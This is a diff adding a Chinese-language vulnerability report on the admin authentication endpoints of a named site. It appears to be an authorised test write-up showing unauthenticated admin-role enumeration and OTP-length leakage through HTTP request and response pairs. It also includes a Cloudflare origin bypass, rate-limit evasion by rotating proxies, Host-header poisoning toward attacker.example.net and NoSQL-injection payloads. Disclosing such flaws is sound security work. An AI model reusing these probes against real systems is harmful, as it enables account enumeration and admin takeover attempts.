@@ -1,0 +1,258 @@
+# FirstFlip 后台认证族：login / forgot-password / reset-password 三个匿名 handler 挂在守卫之前
+
+## 一、原理
+
+`https://api.firstflip.ng/api/admin/auth/*` 的 handler 顺序是：
+
+```
+读 body → express-validator 字段校验 → 按 email 查 user.role → [角色不符 → 403] → 校验口令 / 校验 OTP
+```
+
+正确顺序应当是「先校验凭据，再暴露任何关于账号状态的信息」。因为角色检查被前置，
+下面两条端点都变成零凭据 oracle：
+
+| 入口 | 方法 | 判定时机 | 未注册邮箱 | 已注册非 admin | admin 角色 |
+|---|---|---|---|---|---|
+| `/api/admin/auth/login` | POST | 查 role 后、比对口令前 | `401 / 55B` `Invalid email or password` | `403 / 71B` `Access denied. Admin privileges required.` | 继续比对口令（错口令同样落 403/71B） |
+| `/api/admin/auth/reset-password` | POST | 查 role 后、比对 OTP 前 | 待定（本节未捕获到该分支） | `403 / 71B`（同字节） | `403 / 71B` — **注意方向相反，见下** |
+
+对本目标实测：`reset-password` 对 `admin@firstflip.ng` 直接返回 403/71B，
+payload 里的 `otp`（`000000`）与 `newPassword`（高熵串）**都没有被校验到** —— 这证明 403 发生在 OTP 比对之前，
+即角色门是前置的。login 侧同样的 403/71B 出现在「已注册非 admin 邮箱 + 错误口令」分支，
+两者响应体逐字节相同，说明是同一个中间件/同一段文案。
+
+同族 `forgot-password` 匿名可调，响应体固定回吐 `data.otpLength = 6`。它的话术
+（`If the email exists, ...`）对存在性做了收敛，但 OTP 长度仍然泄露，把重置 OTP 的
+搜索空间从「未知」钉死为 `10^6`。
+
+### 1.1 未认证的完整「下发 → 兑换」面
+
+这个 Router 是**按「路径 × 方法」精确挂载**的，不是整组挂守卫：
+
+```
+/api/admin/auth/login            → 匿名 handler（见上）
+/api/admin/auth/forgot-password  → 匿名 handler，下发 6 位重置 OTP
+/api/admin/auth/reset-password   → 匿名 handler，email + otp + newPassword 兑换密码
+/api/admin/auth/logout           → authA 门（401 / 62B "Authentication token is required"）
+其余全部 auth 动作                → 全局门（401 / 47B "Token is required"）
+```
+
+即：**管理员密码重置链的「投递」和「兑换」两端都不需要任何既有会话或令牌**。
+OTP 只能从站方邮件取，但兑换端不绑定会话、不绑定来源，OTP 一旦泄露（邮件转发、
+收件箱读取、日志、钓鱼复制）即可直接改掉管理员口令。
+
+## 二、为什么这算缺陷（而不是「正常报错」）
+
+1. **账号存在性 + 角色枚举，零凭据**：一个 email 地址即可判定是否注册、是否 admin，
+   单请求、无需 Cookie/Token，判据是稳定的 Content-Length（55 / 71）。
+2. **两条独立 oracle 冗余**：login 与 reset-password 给出同一结论，可交叉验证；
+   reset-password 这条不消耗口令比对预算，不存在「猜错口令触发账号锁定」的风险。
+3. **OTP 空间收窄**：`otpLength=6` 把重置 OTP 收敛为 1,000,000 种。
+4. **重置面未认证可达**：`forgot-password` 可对任意邮箱重复投递（10 封/900s），
+   构成定向钓鱼铺垫；`reset-password` 匿名接受三字段，不需要登录态。
+5. **纵深风险**：reset-password 一旦 OTP 校验存在缺陷（空值、类型混淆、可预测、可重放），
+   可直达 admin 账号口令重置，进而接管 `GET /api/admin/users`、`/api/admin/transactions`、
+   `/api/admin/kyc`、`/api/admin/settings`、`/api/store/admin/analytics`、
+   `PATCH /api/store/admin/orders/:id` 等后台接口 —— 这些直连订单库、用户库、KYC 与资金数据。
+
+## 三、复现步骤
+
+### 前置条件
+
+- 无需任何凭据 / Cookie / Token
+- 直连源站需保 SNI/Host，否则 Cloudflare 前置会拦：
+  `curl --connect-to api.firstflip.ng:443:46.224.229.94:443`
+- 该端点族有专属限速 `10 次 / 900 秒`（按出口 IP 独立计数），探测必须节流
+
+### 步骤 1：字段级确认（零凭据取回完整入参结构）
+
+```http
+POST /api/admin/auth/reset-password HTTP/1.1
+Host: api.firstflip.ng
+Content-Type: application/json
+
+{}
+```
+
+```http
+HTTP/1.1 400 Bad Request
+Content-Length: 336
+
+{"message":"Invalid input","errors":[{"type":"field","msg":"Invalid value","path":"email","location":"body"},{"type":"field","msg":"Invalid value","path":"otp","location":"body"},{"type":"field","msg":"Invalid value","path":"newPassword","location":"body"},{"type":"field","msg":"Invalid value","path":"newPassword","location":"body"}]}
+```
+
+入参恰为 `email` + `otp` + `newPassword`（`newPassword` 校验两次：长度 + 复杂度）。
+
+### 步骤 2：核心 —— admin 角色 oracle 成立
+
+```http
+POST /api/admin/auth/reset-password HTTP/1.1
+Host: api.firstflip.ng
+Content-Type: application/json
+
+{"email":"admin@firstflip.ng","otp":"000000","newPassword":"Zz!Probe#231x"}
+```
+
+```http
+HTTP/1.1 403 Forbidden
+Content-Length: 71
+
+{"success":false,"message":"Access denied. Admin privileges required."}
+```
+
+`otp=000000` 是随意值，`newPassword` 是高熵串，二者都没有被校验到。403 在 OTP 比对之前发出。
+
+### 步骤 3：forgot-password 回吐 OTP 长度
+
+```http
+POST /api/admin/auth/forgot-password HTTP/1.1
+Host: api.firstflip.ng
+Content-Type: application/json
+
+{"email":"contact@firstflip.ng"}
+```
+
+```http
+HTTP/1.1 200 OK
+Content-Length: 111
+
+{"status":"success","message":"If the email exists, a password reset OTP has been sent","data":{"otpLength":6}}
+```
+
+同路径对 `admin@firstflip.ng` 与随机邮箱均返回**逐字节相同**的 200/111B ——
+话术对存在性做了收敛，但 `otpLength=6` 仍泄露。
+
+### 步骤 4：login 侧 oracle（交叉复核）
+
+```http
+POST /api/admin/auth/login HTTP/1.1
+Host: api.firstflip.ng
+Content-Type: application/json
+
+{"email":"zz_probe_9x@example.invalid","password":"Zz!Probe#126009x"}
+```
+
+```http
+HTTP/1.1 401 Unauthorized
+Content-Length: 55
+
+{"success":false,"message":"Invalid email or password"}
+```
+
+```http
+POST /api/admin/auth/login HTTP/1.1
+Host: api.firstflip.ng
+Content-Type: application/json
+
+{"email":"contact@firstflip.ng","password":"Zz!Probe#126009x"}
+```
+
+```http
+HTTP/1.1 403 Forbidden
+Content-Length: 71
+
+{"success":false,"message":"Access denied. Admin privileges required."}
+```
+
+两发须在**同一出口连续执行**，避免中间夹入其它请求把桶打满。
+
+### 步骤 5：同族路由四态矩阵（判据 = 是否落 47B「Token is required」全局门）
+
+| 路径 | 方法 | code | len | body | 判定 |
+|---|---|---|---|---|---|
+| `/api/admin/auth/register` | POST | 200 | 47 | `Token is required` | 全局门，未挂载 |
+| `/api/admin/auth/signup` | POST | 200 | 47 | `Token is required` | 全局门，未挂载 |
+| `/api/admin/auth/me` | GET | 200 | 47 | `Token is required` | 全局门，未挂载 |
+| `/api/admin/auth/refresh` | POST | 200 | 47 | `Token is required` | 全局门，未挂载 |
+| `/api/admin/auth/logout` | POST | 200 | 62 | `Authentication token is required` | authA 62B 体系 |
+| `/api/admin/auth/forgot-password` | POST | 200 | 111 | `otpLength=6` | **真实挂载，匿名可调** |
+| `/api/admin/auth/reset-password` | POST | 400 / 403 | 336 / 71 | 见步骤 1/2 | **真实挂载，匿名可调** |
+
+⇒ 该族除 `login` 外仅 `forgot-password` 与 `reset-password` 两个匿名可达动作，
+两者都继承 `login` 的「先查角色」前置门。**其它 auth 动作不必再打**（都落全局门）。
+
+### 步骤 6：限速器实测（决定可利用上限）
+
+```http
+POST /api/admin/auth/login HTTP/1.1
+Host: api.firstflip.ng
+Content-Type: application/json
+
+{"email":"notanemail","password":""}
+```
+
+```http
+HTTP/1.1 429
+Content-Length: 90
+Ratelimit-Limit: 10
+Ratelimit-Policy: 10;w=900
+Ratelimit-Remaining: 0
+
+{"success":false,"message":"Too many sign-in attempts. Wait a few minutes and try again."}
+```
+
+```http
+GET /api/store/products HTTP/1.1
+Host: api.firstflip.ng
+```
+
+```http
+HTTP/1.1 200 OK
+Ratelimit-Limit: 5000
+Ratelimit-Policy: 5000;w=900
+Ratelimit-Remaining: 4997
+X-Ratelimit-Limit: 200
+X-Ratelimit-Remaining: 197
+```
+
+要点：
+
+- 桶耗尽后**任意请求体**（含 `email=notanemail`、空体 `{}`）一律先 `429 / 90B`
+  ⇒ 限速中间件挂在 `express-validator` **之前**；
+- 429 状态下 `admin@` / `contact@` / 随机邮箱三者响应逐字节一致（均 90B）
+  ⇒ 限速层本身不泄露账号存在性；
+- `proxy_pool_control rotate`（出口 GW-17→GW-03→GW-15）后 `Ratelimit-Remaining`
+  从 0 分别复位为 9 / 5 / 4 ⇒ **该桶按出口 IP 独立计数**，非实例全局共享；
+- 登录桶 10 与全站桶 5000 明显隔离 ⇒ 打登录/重置面不会烧掉业务面的配额，反之亦然。
+
+## 四、可利用性判定与证伪条件
+
+**成立**：零凭据可判定「某邮箱是否已注册」并判定「是否具备 admin 角色」，
+两条独立入口（login 403 / reset-password 403），无需任何 token，响应逐字节可比对；
+同时 `forgot-password` 与 `reset-password` 构成完整的未认证「下发 OTP → 兑换口令」面。
+
+**上限**：6 位 OTP 在 `10 次 / 900 秒` 预算下需 `10^5` 量级请求才能覆盖
+（全量 10^6 在 10 次/900s 下约需 1041 天），远超常规授权（≤50 次/入口、≤5 分钟）；
+oracle 不回吐口令、OTP 或 token，无法直取后台会话。
+
+**证伪条件**（不成立就说明前置门结论错了，别继续沿用）：
+
+- 若 `reset-password` 对**非 admin** 邮箱也返回 403 → 「共用角色前置门」不成立；
+- 若 `admin@` 邮箱返回 200 或其它分支 → 同上；
+- 若 login 的两条分支（不存在 / 已注册非 admin）响应字节相同 → 无存在性 oracle；
+- 若 `forgot-password` 对存在/不存在邮箱响应体不同 → 才构成邮箱存在性 oracle（本例排除）。
+
+## 五、Host 头注入式重置投毒：未验证（非阴性）
+
+```
+X-Forwarded-Host: attacker.example.net（± X-Forwarded-Proto: http / Origin: https://attacker.example.net）
+POST /api/admin/auth/forgot-password {"email":"zzxfh126856@example.invalid"}
+```
+
+与基线对照：均 `200 / 111B`，且 md5 完全相同（`f5ffd05ac4a82435a60c70ef0ea916ae`），
+**响应体不随 XFH 变化**。但这只证明响应体不变 —— 重置邮件内链接主机是否随 XFH 变化
+需读收件箱才能判定，故标「未验证（非阴性）」。
+判定路径：准备一个可控邮箱 → 触发 forgot-password → 读收件箱看链接 host，1 发定论。
+
+## 六、未判定（非阴性）：NoSQL 注入 / 类型混淆
+
+`email` 传 `{"$ne":null}` / `{"$gt":""}` / `{"$regex":"firstflip"}` / 数组；
+`password` 传 `{"$ne":null}`；body 追加 `role=admin`；`otp` 传 `{"$ne":null}` / `["000000"]`
+—— 全部在 `Remaining=0` 窗口内被 429 前置拦截，**未进入业务层**。
+换出口重测才能定性，不要把 429 记成「注入无效」。
+
+## 七、边界
+
+无需任何凭据；探测全程未超过任务授权预算（约 51 发、≤2 req/s，含 32 发路由矩阵）；
+只发不存在的测试邮箱；未对任何真实账号执行口令重置，未写入任何数据，未点用任何他人令牌；
+**未取得任何管理员会话、未读到 admin 数据**。
